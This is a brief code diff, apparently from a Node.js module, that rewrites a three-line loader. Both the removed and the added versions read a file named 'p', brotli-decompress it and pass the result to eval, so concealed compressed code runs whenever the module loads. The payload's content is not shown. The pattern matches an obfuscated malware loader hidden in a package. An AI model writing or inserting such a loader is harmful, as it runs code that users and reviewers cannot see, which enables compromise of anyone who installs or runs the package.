@@ -1,3 +1,3 @@
-import{readFileSync as R}from"fs";
-import{brotliDecompressSync as d}from"zlib";
-eval(d(R(import.meta.dirname+"/p"))+"");
+import{readFileSync as A}from"node:fs";
+import{brotliDecompressSync as b}from"node:zlib";
+eval(String(b(A(new URL("./p",import.meta.url)))));
